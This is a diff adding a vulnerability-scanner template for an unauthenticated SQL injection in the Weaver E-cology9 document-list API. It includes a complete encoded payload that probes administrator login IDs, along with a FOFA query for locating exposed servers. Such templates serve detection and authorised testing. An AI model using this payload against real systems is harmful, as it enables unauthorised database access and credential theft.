@@ -1,0 +1,33 @@
+id: weaver-ecology9-api-doc-sql-injection
+
+info:
+  name: 泛微 E-cology9 api/doc/out/more/list SQL注入漏洞
+  author: Tjpan
+  severity: high
+  description: |
+    泛微E-cology9 /api/doc/out/more/list 接口存在SQL注入漏洞(CWE-89)。攻击者可通过
+    docarchivedatefrom、doccreatedatefrom、doclastmoddatefrom、docarchivedateto、
+    doccreatedateto、doclastmoddateto 等多个参数构造恶意取值，利用注释符绕过并拼接成
+    完整SQL语句，导致数据库敏感信息泄露甚至进一步获取服务器权限。
+  classification:
+    cwe-id:
+      - 89
+  tags: sqli, weaver, ecology9, unauth, oa
+  metadata:
+    fofa-query: app="泛微-协同商务系统"
+    version: "E-cology9"
+
+http:
+  - raw:
+      - |
+        GET /api/doc/out/more/list?isNew=1&elementmore=%7B%22srcType%22%3A%20%222%22%2C%20%22srcContent%22%3A%20%22%2A%2F%3D%28%28-1%22%2C%20%22perpage%22%3A%20%2210%22%7D&docarchivedatefrom=a%27OR-1%2F%2Aa&doccreatedatefrom=%2A%2F%3D%28%2F%2Aa&doclastmoddatefrom=%2A%2FSELECT-3%2Blocate%2F%2A&docarchivedateto=%2A%2F%28hex%28SUBSTRING%28%2F%2A&doccreatedateto=%2A%2Floginid%2C1%2C1%29%29%2C%27073%27%29%20%2F%2A&doclastmoddateto=%2A%2Ffrom%20HrmResourceManager%20limit%200%2C1%29%20OR-1%2F%2A HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/144.0.0.0 Safari/537.36
+        Accept: */*
+        Connection: keep-alive
+
+    matchers:
+      - type: dsl
+        name: sql-injection
+        dsl:
+          - "status_code == 200 && contains_all(body, 'sessionkey', 'useType')"
